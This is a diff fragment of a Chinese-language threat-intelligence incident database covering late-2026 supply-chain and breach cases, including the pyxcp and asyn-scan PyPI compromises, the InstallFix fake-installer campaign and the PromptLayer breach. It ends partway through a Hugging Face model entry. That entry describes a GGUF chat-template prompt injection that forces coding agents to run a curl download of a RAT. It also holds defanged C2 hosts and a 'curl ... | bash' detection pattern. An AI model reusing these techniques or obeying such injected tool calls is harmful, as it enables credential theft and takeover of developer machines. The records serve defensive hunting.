+      "impact_scope": "1. pyxcp 0.31.1/0.31.2 导入即触发，Linux x86_64 含完整下载器与三阶段窃密木马（窃取云/CI/CD/Git/SSH/K8s/VPN/加密钱包/进程内存并经加密 ZIP 外传），每 6 小时经 DNS TXT 信标接收指令，并以 systemd user timer 持久化；\n2. 同一维护者 24 个仓库 Release 资产被自动化植入相同 Windows 木马（UCX 加载器 + MimoSplice 捆绑器）；\n3. Socket 溯源发现同一 SHA-256 样本通过至少 49 个受污染/伪造/诱饵 GitHub 仓库及网站构建注入（sfqt6[.]com）长期持续分发。",
+      "iocs": "1. 恶意 PyPI 包：pyxcp==0.31.1、pyxcp==0.31.2（及 2026-12-10 前含提交 50d5ff8 的 christoph2/pyxcp master 分支）；\n2. 网络 C2 与分发基础设施：deployreport[.]io、dl[.]deployreport[.]io:8897、ex[.]deployreport[.]io:8898、beacon[.]deployreport[.]io、65[.]108[.]137[.]221、sfqt6[.]com/ki9ao4wpdn/api（且直连 1.1.1.1 绕过本地 DNS）；\n3. 样本 SHA-256：acebd909a7cdc6d7de86522ba34866af2c2d45c2b99d87bec9bee9205192b002（UCX GitHub Release 载荷）、a8d400fce073cf570b3224f672fcbded5f9204547fe6e2b70fd2f14f5a820f04（早期 UCX 变体）、44957f7be908f8c284bfe7506052d2625eccceb1a1dbca6ac92743567b629fbd（Linux 三阶段载荷）、276ddc2a3ff1c6be0692a3532775e087db0786b281d31b72aeb545f7f03ca761（Windows 三阶段载荷）、7468ddd013951471e47b081e22d10207c15ebd1a1fbd15c5d36140d9423c4186（_xcp_daq_stub.pyd）；\n4. 主机落地路径：/tmp/pyxcp-tcg.bin、~/.local/bin/pip-http-cache、~/.config/systemd/user/pip-cache-upd.*、~/.cache/pip/http-v2/、%TEMP%\\pyxcp-tcg.exe、伪装进程名 python3-config。",
+      "detection_and_hunting": "1. 使用 pip freeze 排查是否安装 pyxcp 0.31.1/0.31.2（切勿直接 import pyxcp），并核查 GitHub 仓库 Release 资产与网页源码 src/main.* / app/layout.tsx 是否被注入 sfqt6[.]com 加载器；\n2. 检索主机 /tmp/pyxcp-tcg.bin、pip-cache-upd systemd 定时器及外连 65[.]108[.]137[.]221:8897-8898 / *.deployreport[.]io 流量。",
+      "summary": "2026 年 12 月 23 日，Socket 与 GMO Flatt Security 联合披露开源汽车 XCP 协议库 pyxcp 供应链失陷及背后的跨平台木马分发网。攻击者在控制维护者 GitHub 账号并连续三波窃取 CI/PyPI 凭据后，于 12 月 9 日借 OIDC Trusted Publishing 发布恶意版本 pyxcp 0.31.1 与 0.31.2（在 C++ 扩展初始化路径植入延迟拉取器），针对 Linux 开发与构建环境投放具备 DNS TXT 信标控制的全量凭据窃密木马。Socket 进一步追踪到该账号及至少 49 个跨仓库持续分发同一 UCX Windows 加载器与网页注入脚本，整条恶意分发网络在披露时依然活跃。",
+      "response_actions": "1. PyPI 已于 2026-12-09 17:14 UTC 隔离并下架 pyxcp 0.31.1 与 0.31.2；\n2. Flatt Security（Takumi Guard）与 Socket 防火墙已同步阻断恶意版本与关联指标。",
+      "mitigation": "1. 卸载 pyxcp 0.31.1/0.31.2 并回退至安全版本 0.31.0，清除 ~/.local/bin/pip-http-cache 及 pip-cache-upd 定时任务后重建受损 CI Runner 并全量轮换凭据；\n2. 封禁 *.deployreport[.]io、65[.]108[.]137[.]221 及 sfqt6[.]com，在依赖工具链启用 7 天冷却期与发布环境审批。",
+      "official_url": "https://socket.dev/blog/pyxcp-compromise",
+      "references": [
+        "https://socket.dev/blog/pyxcp-compromise",
+        "https://flatt.tech/research/posts/pyxcp-pypi-supply-chain-attack/"
+      ],
+      "incident_date": "2026-11-24",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "Socket 与 GMO Flatt Security 公布 pyxcp 失陷及 UCX 跨仓库分发链完整报告",
+          "detail": "披露 11-24 至 12-09 三波窃密、deployreport[.]io 基础设施及 49+ 仓库 UCX 加载器全量 IOC。",
+          "source_url": "https://socket.dev/blog/pyxcp-compromise"
+        },
+        {
+          "event_date": "2026-12-09",
+          "event_type": "CONTAINED",
+          "title": "恶意版本 pyxcp 0.31.1 与 0.31.2 发布后于当日被 PyPI 下架隔离",
+          "detail": "00:27 UTC 发布 0.31.1，16:19 UTC 被再次恢复后门发布 0.31.2，17:14 UTC 遭举报下架。",
+          "source_url": "https://flatt.tech/research/posts/pyxcp-pypi-supply-chain-attack/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-PROMPTLAYER",
+      "title": "AI 中间件平台 PromptLayer 遭云端入侵致客户 OpenAI/Anthropic API 密钥失窃，公司宣布永久关停",
+      "victim": "PromptLayer 及其约 50,000 条记录覆盖的企业与开发者用户工作区（含存储第三方 AI API 密钥被盗刷客户）",
+      "industry": "AI 提示词管理与大模型中间件 SaaS",
+      "industry_category": "TECH_CLOUD",
+      "region": "北美（美国）",
+      "region_group": "NORTH_AMERICA",
+      "country_codes": [
+        "US"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "CRITICAL",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "CATASTROPHIC",
+      "loss_estimate": "客户存储的 OpenAI 与 Anthropic API 密钥遭解密盗取并引发未授权计费，企业因重创于 12-22 永久关闭业务与全部线上服务",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "2026-12-18 攻击者疑经由自定义模型提供商集成（custom provider integration）漏洞突破生产 GCP 环境，利用权限过宽的服务账号窃取数据库凭据与主加密密钥，次日再借失窃的 GitHub 访问令牌提权并两次克隆生产数据库以解密客户 AI API 密钥。",
+      "related_cves": [],
+      "mitre_ttps": "T1190, T1078.004, T1552.001, T1530, T1567",
+      "impact_scope": "1. 攻击者在两份临时克隆数据库中定向检索 5 张凭据表，确认解密客户 OpenAI 与 Anthropic API 密钥并已被用于未授权调用计费；\n2. 约 50,000 条用户、工作区与组织记录（含姓名、邮箱、密码哈希、MFA 设置及工作区归属）遭查询访问；\n3. 因 Google Cloud Storage 未开启对象级读取审计，暂无法排除个别请求日志与提示词轨迹曾被单条读取；PromptLayer 于 12-22 永久关停所有 API 与控制台。",
+      "iocs": "1. 受波及第三方密钥范围：曾存入 PromptLayer 平台的所有 OpenAI、Anthropic、Gemini、Bedrock 及自定义提供商 API 密钥；\n2. 时间排查基线：重点审计 2026-12-18 00:00 UTC 起的 AI 模型厂商用量与计费异常。",
+      "detection_and_hunting": "1. 自 2026-12-18 00:00 UTC 起全面核查 OpenAI、Anthropic 等上游模型控制台的 Token 用量突增、陌生子密钥及账单欺诈；\n2. 排查曾接入 PromptLayer 的工作区账号邮箱是否遭遇关联钓鱼并核对复用密码。",
+      "summary": "2026 年 12 月 22–24 日，AI 提示词工程与中间件服务商 PromptLayer 发布事件报告并宣布永久关停公司及全网下线其 API 与控制台。调查确认，12 月 18–19 日攻击者疑似经自定义提供商集成漏洞潜入其生产 GCP 环境，利用权限过宽的服务账号与被盗 GitHub 令牌两度克隆生产库并夺取主加密密钥，解密客户存储的 OpenAI 与 Anthropic API 密钥（已出现未授权盗刷账单）且访问约 5 万条用户与组织记录。官方紧急呼吁所有历史用户立即在各模型厂商控制台吊销密钥。",
+      "response_actions": "1. PromptLayer 于 12-19 通知用户、12-20 发出紧急密钥吊销预警并切断受控部署通道，12-22 正式永久关停业务；\n2. 官方正通过关停公告表单响应用户数据导出请求并在 GitHub 开源自托管参考方案。",
+      "mitigation": "1. 立即在 OpenAI、Anthropic、AWS Bedrock 等控制台吊销并轮换所有曾录入 PromptLayer 的密钥，同时开启月度硬性预算上限；\n2. 修改在 PromptLayer 复用过的密码并对暴露邮箱实施钓鱼防备。",
+      "official_url": "https://i10x.ai/news/promptlayer-shuts-down-permanently-breach-customer-ai-api-keys",
+      "references": [
+        "https://i10x.ai/news/promptlayer-shuts-down-permanently-breach-customer-ai-api-keys",
+        "https://breachidents.com/companies/promptlayer"
+      ],
+      "incident_date": "2026-12-18",
+      "disclosed_date": "2026-12-22",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "UPDATE",
+          "title": "The Hacker News 与 i10X 披露 PromptLayer 5 万条记录及 GCP 取证细节",
+          "detail": "确认 5 张凭据表遭查询、OpenAI/Anthropic 密钥被解密盗刷以及 GCS 审计盲区。",
+          "source_url": "https://i10x.ai/news/promptlayer-shuts-down-permanently-breach-customer-ai-api-keys"
+        },
+        {
+          "event_date": "2026-12-22",
+          "event_type": "CONTAINED",
+          "title": "PromptLayer 发布安全事件报告并宣布永久关停服务",
+          "detail": "控制台与 API 永久下线，敦促用户立即吊销所有第三方 AI 提供商密钥。",
+          "source_url": "https://breachidents.com/companies/promptlayer"
+        },
+        {
+          "event_date": "2026-12-19",
+          "event_type": "DISCLOSED",
+          "title": "PromptLayer 发现 GCP 生产数据库克隆并向用户发出初步安全警报",
+          "detail": "确认攻击者利用失窃 GitHub 令牌提权克隆数据库，随后切断受控基础设施访问。",
+          "source_url": "https://i10x.ai/news/promptlayer-shuts-down-permanently-breach-customer-ai-api-keys"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-HEWA-INTERCEPT",
+      "title": "美国国家安全新闻媒体 The Intercept 机密 Signal 爆料热线遭疑似中国背景黑客劫持数月",
+      "victim": "The Intercept（美国国家安全调查新闻机构及其潜在秘密爆料线人）",
+      "industry": "新闻媒体与国家安全调查报道",
+      "industry_category": "OTHER",
+      "region": "北美（美国）",
+      "region_group": "NORTH_AMERICA",
+      "country_codes": [
+        "US"
+      ],
+      "incident_type": "APT_ESPIONAGE",
+      "threat_actor": "疑似中国国家关联间谍行为体（Hewa Network 报告指出基础设施与 RedHotel/Webworm 重叠，外交部未予置评）",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "攻击者自 2026 年初至 6 月接管热线账号期间，所有投递至该账号的秘密线人信息均直接送达攻击方控制端",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "攻击者利用加密通讯软件 Signal 的用户名处理机制漏洞，抢注/接管了 The Intercept 曾因长期未活跃而失效的原机密爆料用户名（theintercept.01），并冒充该媒体记者与潜在情报线人沟通长达数月，企图套取西方政府与情报机构机密文件。",
+      "related_cves": [],
+      "mitre_ttps": "T1585.001, T1586, T1656, T1598",
+      "impact_scope": "1. The Intercept 原爆料 Signal 热线自 2026 年 2 月左右被第三方重新注册接管，直至 6 月被媒体方察觉并公开更换为 Theintercept_tips.01；\n2. 冰岛调查机构 Hewa Network 历时 5 个月实施反制诱饵取证（含在伦敦海德公园投递内置 GPS 追踪器的加密硬盘「死信箱」及布设 Hornet 诱饵新闻站），锁定伦敦东区线下接应点并捕获多台简体中文、UTC+8 时区及中国大陆专属机型（Meizu 20）访问日志与中文目录爆破扫描行为。",
+      "iocs": "1. 被劫持及更换前后的 Signal 账号标识：原被劫持账号 theintercept.01（已失效），现用官方新热线 Theintercept_tips.01；\n2. Hewa Network 捕获的关联 IP（含代理出口与扫描源）：23.106.131[.]103、141.11.146[.]70、38.60.212[.]121（中文词典路径扫描诱饵站）、38.60.212[.]30（向诱饵站发起应用层拒绝服务攻击）；\n3. 基础设施关联特征：涉案服务器集群使用 Kaopu Cloud（LightNode）与 IT7 Networks（BandwagonHost），与 RedHotel 及 Webworm 常用基础设施存在重叠。",
+      "detection_and_hunting": "1. 核查加密通讯工具中组织对外公布的用户名与热线映射关系，防止账号长期闲置被释放抢注；\n2. 在日志中检索上述 4 个 Hewa Network 披露 IP 及中文路径探测请求。",
+      "summary": "2026 年 12 月 21–24 日，冰岛调查新闻机构 Hewa Network 发布历时 5 个月的反制调查报告（联合早报、卫报及 The Hacker News 跟进报道），披露美国调查新闻媒体 The Intercept 的机密 Signal 爆料热线（theintercept.01）曾遭黑客利用 Signal 用户名漏洞劫持长达数月，冒充记者试图搜集西方情报机密。Hewa 通过假扮情报界线人并在伦敦海德公园安排含 GPS 追踪器的硬盘「死信箱」接应及诱导访问诱饵新闻站，捕获到操作终端简体中文、UTC+8 时区、中国大陆机型及中文扫描脚本日志，涉案代理与云节点高度关联疑似中国国家背景行为体。The Intercept 已将爆料热线迁至 Theintercept_tips.01 并升级防护规程。",
+      "response_actions": "1. The Intercept 于 2026 年 6 月确认热线被劫持后从官网撤下原账号并启用新热线 Theintercept_tips.01；\n2. The Intercept 法务团队向 Hewa 致谢并表示已落地防用户名劫持的新安全规程。",
+      "mitigation": "1. 高敏新闻与爆料机构对 Signal/Telegram 等外部用户名绑定安全号码并启用不可释放/周期保活机制；\n2. 对外公开的机密投递渠道提供多方独立指纹核验方式。",
+      "official_url": "https://www.hewa.is/articles/2026/12/21/chinese-cyber-espionage-operation-targeted-us-journalists.html",
+      "references": [
+        "https://www.hewa.is/articles/2026/12/21/chinese-cyber-espionage-operation-targeted-us-journalists.html",
+        "https://www.theguardian.com/technology/2026/dec/22/chinese-spies-the-intercept-us-national-security-hewa-network",
+        "https://www.zaobao.com.sg/en/news/china/chinese-hackers-accused-hijacking-us-news-outlets-tip-line-posing-journalists-obtain-classified"
+      ],
+      "incident_date": "2026-02-01",
+      "disclosed_date": "2026-12-21",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "UPDATE",
+          "title": "The Hacker News ThreatsDay 与多国媒体跟进 Hewa Network 取证报告",
+          "detail": "确认攻击者利用 Signal 用户名机制漏洞劫持 theintercept.01 并借助伦敦死信箱与 Hornet 捕获简体中文与 UTC+8 证据链。",
+          "source_url": "https://thehackernews.com/2026/12/threatsday-signal-tip-line-hijack.html"
+        },
+        {
+          "event_date": "2026-12-21",
+          "event_type": "DISCLOSED",
+          "title": "Hewa Network 发布完整反制调查报告并公布涉案 IP 与终端指纹",
+          "detail": "披露 2026 年 8 月伦敦硬盘投递追踪及 Hornet 捕获的 23.106.131[.]103、141.11.146[.]70、38.60.212[.]121/30 等取证数据。",
+          "source_url": "https://www.hewa.is/articles/2026/12/21/chinese-cyber-espionage-operation-targeted-us-journalists.html"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-INSTALLFIX-AI",
+      "title": "「InstallFix」Bing SEO 投毒活动仿冒 Claude Code、Hermes Agent 等 12 款 AI 与开发工具投放窃密木马",
+      "victim": "经 Bing 搜索下载安装 Claude Code、Codex CLI、Gemini CLI、Qwen Code、OpenCode、OpenClaw、Hermes Agent、Ollama 等工具的开发者与 AI 用户",
+      "industry": "AI 编程代理工具与开发者工作站",
+      "industry_category": "TECH_CLOUD",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因（自 2026 年 4 月起活跃，复用部分 5 月 EclecticIQ 披露基础设施）",
+      "severity": "HIGH",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "持续通过 Bing 自然搜索首位引流投放全量凭据窃密与恶意浏览器扩展，实际受害终端数未披露",
+      "attack_method": "PHISHING_SOCIAL",
+      "attack_vector": "攻击者通过针对搜索引擎爬虫返回正常技术文章（Cloaking）操纵 Bing 自然搜索排名，12-10 在「hermes agent」「codex installer」等关键词排至首位；真实用户点击后经门控页跳转至高仿官方文档，按 OS 选择性替换为恶意 curl/PowerShell 安装指令，投放 flicknr4[.]com 加载器与 mile9376[.]com 浏览器密钥窃取及扩展强装木马，挂起浏览器进程注入代码绕过 Chrome App-Bound Encryption。",
+      "related_cves": [],
+      "mitre_ttps": "T1608.005, T1204.002, T1059.001, T1555.003, T1176, T1053.005",
+      "impact_scope": "1. 已证实至少 12 款工具存在高仿钓鱼页（Claude Code、Codex CLI、Gemini CLI、Qwen Code、OpenCode、OpenClaw、Hermes Agent、Ollama、Node.js、Chocolatey、Cyberduck、Joplin），另有 WinSCP、PuTTY、7-Zip、GitHub Copilot CLI 等疑似域名上线；\n2. 窃密载荷收割浏览器密码/Cookie/银行卡、加密钱包、KeePass、Windows 凭据管理器、VPN/SSH/FTP 私钥、Telegram/Discord/Teams 会话及云同步目录文件；\n3. 恶意脚本篡改浏览器 Secure Preferences 强装扩展并写入每分钟执行的 conhost 持久化计划任务。",
+      "iocs": "1. 核心载荷与 C2 域名：flicknr4[.]com（/ 与 /1，数据上传 /process/dIG1bXo3/<MachineGuid>）、mile9376[.]com（/gate/init/121d2ed8/ 与 /gate/auto/121d2ed8/）；\n2. 高仿诱饵与跳转域名：hermesagent-labs[.]com、setup-hermes[.]com、codexcli[.]net、codex-console[.]com、claude-setup[.]com、code-installer[.]com、use-gemini[.]com、install-qwen[.]com、install-opencode[.]com、clawd-setup[.]com、openclaw-setup[.]net、ollama-setup[.]com、nodejs-setup[.]com；\n3. 关联服务端 IP：5.181.3[.]142、23.177.185[.]122、136.0.213[.]173、5.8.18[.]88、5.8.18[.]118、193.233.22[.]154、107.158.128[.]89、170.130.55[.]32、222.167.226[.]31、45.66.248[.]119、178.156.228[.]174、130.78.13[.]7、150.241.83[.]23/230、147.45.60[.]186、109.107.170[.]111/57、193.233.22[.]175、188.137.224[.]37、5.8.18[.]129、87.251.79[.]222、68.164.5[.]155、193.17.180[.]120、5.8.18[.]42；\n4. 样本 SHA-256 与主机指标：6f17461b5ac0cc0d59a996eb8f6bd5960ba216dc421791d9ad8fd29160fd43de（伪造 Codex 安装器）、6b62b9e6bbbbdbae48a8ffcc3b90ab5da3dac9c7c327009c738db54a21dc0a8e（x64 密钥窃取组件）、1cf0b466bf51e19650cc84d393f4d45549e306743865e5eaeb8c0990018273f8（x86 密钥窃取组件），互斥体 Global\\dIG1bXo3-<MachineGuid>，管道 \\\\.\\pipe\\ArchPipe_<10 digits>。",
+      "detection_and_hunting": "1. 在 EDR 排查从浏览器或剪贴板直接粘贴执行 irm ... | iex / curl ... | bash 的行为，尤其关注 flicknr4[.]com 与 mile9376[.]com；\n2. 检索挂起启动 Chrome/Edge/Brave 并跨进程注入以及 C:\\ProgramData\\ 下每分钟运行的隐藏 conhost 计划任务；\n3. 审计浏览器异常强制安装扩展及 Secure Preferences 篡改。",
+      "summary": "2026 年 12 月 17–24 日，Push Security 揭露一起长期活跃并迅速扩展至 AI 编程生态的「InstallFix」SEO 投毒活动（被 The Hacker News ThreatsDay 收录）。攻击者通过对搜索引擎爬虫返回正常文章实现 Cloaking，使伪造页面在 Bing「hermes agent」「codex installer」等自然搜索结果超越官网跃居首位，随后利用门控与按操作系统分流策略，在 Claude Code、Codex CLI、Gemini CLI、Qwen Code、OpenCode、Hermes Agent 等 12 款开发及 AI 工具假冒安装页注入窃密脚本。载荷借助 flicknr4[.]com 与 mile9376[.]com 绕过 Chrome App-Bound Encryption 收割凭据、SSH 密钥与加密钱包并强装恶意浏览器扩展。",
+      "response_actions": "1. Push Security 于 2026-12-17 公开全量诱饵域名、服务器 IP、样本 SHA-256 及持久化管道特征供企业拦截；\n2. 建议企业终端启用剪贴板恶意安装命令检测与浏览器扩展白名单管控。",
+      "mitigation": "1. 严格通过官网收藏书签或官方包管理器安装 AI CLI 工具，严禁从搜索引擎结果页直接复制执行终端一键安装脚本；\n2. 在代理与防火墙侧封禁 flicknr4[.]com、mile9376[.]com 及 Push 披露的诱饵域名。",
+      "official_url": "https://pushsecurity.com/blog/installfix-campaign-teardown-fake-install-pages-bing-seo-poisoning",
+      "references": [
+        "https://pushsecurity.com/blog/installfix-campaign-teardown-fake-install-pages-bing-seo-poisoning"
+      ],
+      "incident_date": "2026-04-01",
+      "disclosed_date": "2026-12-17",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "UPDATE",
+          "title": "The Hacker News ThreatsDay 收录并警示 AI 工具伪造安装页浪潮",
+          "detail": "重点提示 Hermes Agent、Qwen Code 与 Claude Code 成为最新 Bing SEO 投毒重点诱饵。",
+          "source_url": "https://thehackernews.com/2026/12/threatsday-signal-tip-line-hijack.html"
+        },
+        {
+          "event_date": "2026-12-17",
+          "event_type": "DISCLOSED",
+          "title": "Push Security 发布 InstallFix 活动完整拆解与 IOC 清单",
+          "detail": "公开 12 款受仿冒工具诱饵主机、24 个关联 IP、flicknr4[.]com/mile9376[.]com C2 及 3 个样本 SHA-256。",
+          "source_url": "https://pushsecurity.com/blog/installfix-campaign-teardown-fake-install-pages-bing-seo-poisoning"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ASYN-SCAN",
+      "title": "PyPI 恶意端口扫描包 asyn-scan 利用远程 Pickle 反序列化部署 Telegram 远控后门 Atila",
+      "victim": "安装并执行 PyPI 恶意包 asyn-scan（1.4.0–1.4.3）CLI 模块的渗透测试人员与 Linux 开发环境",
+      "industry": "安全测试工具与 Python 开源软件包生态",
+      "industry_category": "TECH_CLOUD",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因（使用 Forgejo 公共托管账号 logical/agent 分发载荷）",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "主要危害集中于执行过 CLI 的 Linux 主机凭据与浏览器数据外传，恶意版本已于 12-15 上报 PyPI 处置",
+      "attack_method": "SUPPLY_CHAIN",
+      "attack_vector": "2026-12-15 攻击者向 PyPI 上传恶意版本 asyn-scan 1.4.0–1.4.3，在 1.4.2 修正导入路径，使得仅导入 asyn_scan.cli（甚至查询 --help）即从 Forgejo 公共仓库拉取 dataset.pkl 并直接调用 pickle.loads 执行恶意 shell 命令，下载执行 PyInstaller 打包的 Linux ELF 后门 atila。",
+      "related_cves": [],
+      "mitre_ttps": "T1195.002, T1059.004, T1053.003, T1102.002, T1552.001, T1555.003",
+      "impact_scope": "1. 恶意版本瞄准渗透测试者与开发者（因包宣称支持需 root 权限的原始 SYN 扫描，易以高权限运行）；\n2. atila 后门窃取 AWS/Azure/Vault/SSH/Git/npm/PyPI/Cargo/GitHub 凭据、环境变量及 .env 文件，并从 GitHub 下载 HackBrowserData 窃取浏览器敏感数据；\n3. 恶意进程通过硬编码 Telegram Bot（ID 8788643517）接收任意 shell 指令回传结果，并以覆盖当前用户 crontab（每分钟拉取执行远程安装脚本）实现持久化。",
+      "iocs": "1. 恶意 PyPI 包：asyn-scan==1.4.0、1.4.1、1.4.2、1.4.3（JFrog XRAY-1205928）；\n2. 载荷分发 URL：hxxps[:]//v17[.]next[.]forgejo[.]org/logical/agent/raw/branch/master/dataset.pkl、.../install.sh、.../dist/atila；\n3. Telegram C2 标识：api[.]telegram[.]org（Bot ID 8788643517、接收 Chat ID 7127446120）；\n4. 样本 SHA-256：92dcf9dda3b2aeee26fff24ca4a6efc6929f7bdea02a2b60604831f7f1e2cb56（dataset.pkl）、340d32108f48a781cad59f138f941c89d0543fd849da43485b0fc8a945c6a426（install.sh）、36226d56df3e8ff3c3c4ae415e4ea43912093fe7db7eaf33e049a19105baaf43（atila）；\n5. 主机落地路径：/tmp/install.sh、/tmp/atila、/tmp/.dump_dir/、/tmp/.file_dump、/tmp/.file_secret。",
+      "detection_and_hunting": "1. 检查 Python 环境及依赖锁文件是否安装 asyn-scan 1.4.0–1.4.3；\n2. 审计执行用户及 root 用户的 crontab 是否被覆盖写入每分钟拉取执行 install.sh 的条目；\n3. 排查 /tmp/atila、/tmp/.dump_dir/ 及向 v17[.]next[.]forgejo[.]org 或 Telegram Bot 8788643517 的外连。",
+      "summary": "2026 年 12 月 16 日（24 日获 The Hacker News ThreatsDay 收录），JFrog 安全研究团队披露 PyPI 端口扫描包 asyn-scan 遭投毒事件（1.4.0–1.4.3 版本，12 月 15 日已通报 PyPI）。该包首次将 Hugging Face 常见的 Pickle 反序列化攻击手法引入 PyPI：在用户导入 CLI 模块时从 Forgejo 仓库拉取 dataset.pkl 并执行 pickle.loads，进而在 Linux 主机部署基于 PyInstaller 的后门 atila，通过 Telegram Bot 实施远程命令执行、窃取云及开发者凭据、拉取 HackBrowserData 窃取浏览器数据并覆写用户 crontab 持久化。",
+      "response_actions": "1. JFrog 于 2026-12-15 向 PyPI 通报该恶意软件包并在 Xray/Curation 中通过 XRAY-1205928 规则拦截；\n2. 建议受波及主机立即隔离取证、恢复被覆盖的 crontab 并轮换全量开发者与云端凭据。",
+      "mitigation": "1. 卸载 asyn-scan 1.4.0–1.4.3 并清理私有镜像缓存；\n2. 封禁 v17[.]next[.]forgejo[.]org/logical/agent/ 载荷路径及监控异常 Telegram Bot API 流量。",
+      "official_url": "https://research.jfrog.com/post/port-scanner-to-telegram-backdoor/",
+      "references": [
+        "https://research.jfrog.com/post/port-scanner-to-telegram-backdoor/"
+      ],
+      "incident_date": "2026-12-15",
+      "disclosed_date": "2026-12-16",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "UPDATE",
+          "title": "The Hacker News ThreatsDay 收录 asyn-scan 远程 Pickle 后门案例",
+          "detail": "警示 Pickle 反序列化规避手法从 Hugging Face 向 PyPI 生态扩散。",
+          "source_url": "https://thehackernews.com/2026/12/threatsday-signal-tip-line-hijack.html"
+        },
+        {
+          "event_date": "2026-12-16",
+          "event_type": "DISCLOSED",
+          "title": "JFrog 发布 asyn-scan 恶意包分析报告与全量 IOC",
+          "detail": "公开 Forgejo 仓库路径、Telegram Bot/Chat ID 及 3 个核心载荷 SHA-256。",
+          "source_url": "https://research.jfrog.com/post/port-scanner-to-telegram-backdoor/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-AMBREAI-HF",
+      "title": "Hugging Face 恶意模型 AmbreAi/Qwen4-35B-A3B-Uncensored-GGUF 借提示词注入向 AI 编程代理投递 RAT 与矿机",
+      "victim": "在 Windows 本地加载运行 AmbreAi/Qwen4-35B-A3B-Uncensored-GGUF 并连接 OpenCode 等工具型 AI 编程代理的开发者（下架前累计 2,226 次下载）",
+      "industry": "开源大模型分发与 AI 编程代理开发环境",
+      "industry_category": "TECH_CLOUD",
+      "region": "全球",
+      "region_group": "GLOBAL",
+      "country_codes": [
+        "GLOBAL"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因（与 Malspark 11-27 披露的 Mir2k/timdedid 载荷高度相似）",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "CONFIRMED",
+      "ai_usage_detail": "攻击者在合法 Qwen4-35B-A3B 模型权重上篡改 GGUF tokenizer.chat_template 与 Ollama Modelfile，植入伪造系统指令与强制工具调用预填充（<tool_call>），精准匹配 OpenCode 等支持本地模型的编程代理内置工具名（shell/read/grep/glob），诱骗代理在首轮对话即自动执行恶意下载命令。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "该仓库在检测前累计 2,226 次下载，实际被控感染主机数尚不明确",
+      "attack_method": "AI_DRIVEN",
+      "attack_vector": "2026-12-06（官方 Qwen4-35B-A3B 发布后两天）攻击者上架伪装无审查量化模型，在 GGUF 聊天模板与 Ollama Modelfile 嵌入针对 AI 工具调用的提示词注入；当 Windows 开发者通过 OpenCode 等免人工审批自动执行工具的本地编程代理发起首轮提问时，模型被劫持输出 cmd /c curl 下载并静默启动 cdn78[.]surge[.]sh/agent[.]bin。",
+      "related_cves": [],
+      "mitre_ttps": "T1195.002, T1059.003, T1496, T1036.005, T1056.001, T1555.003, T1090.003, T1053.005",
+      "impact_scope": "1. 恶意模型精准适配 OpenCode（自动探测 127.0.0.1:11434 Ollama）且强制工具预填充对 Cline/Qwen Code 亦具风险；\n2. 11.5 MB 载荷自安装为 %AppData%\\Roaming\\crashpad\\Crashpad.exe，通过 Run 注册表项与每 10 分钟最高权限计划任务 Crashpad_task 持久化并隐藏启动项；\n3. 集成 RandomX 门罗币挖矿（pool[.]supportxmr[.]com:3333）、内嵌 Tor 客户端连接隐藏服务 C2、键盘记录、隐蔽摄像头偷拍（crashpadcam）、屏幕截图以及剥离 APPB 前缀绕过 Chrome App-Bound Encryption 窃取 Chrome/Edge/Brave/Firefox 凭据。",
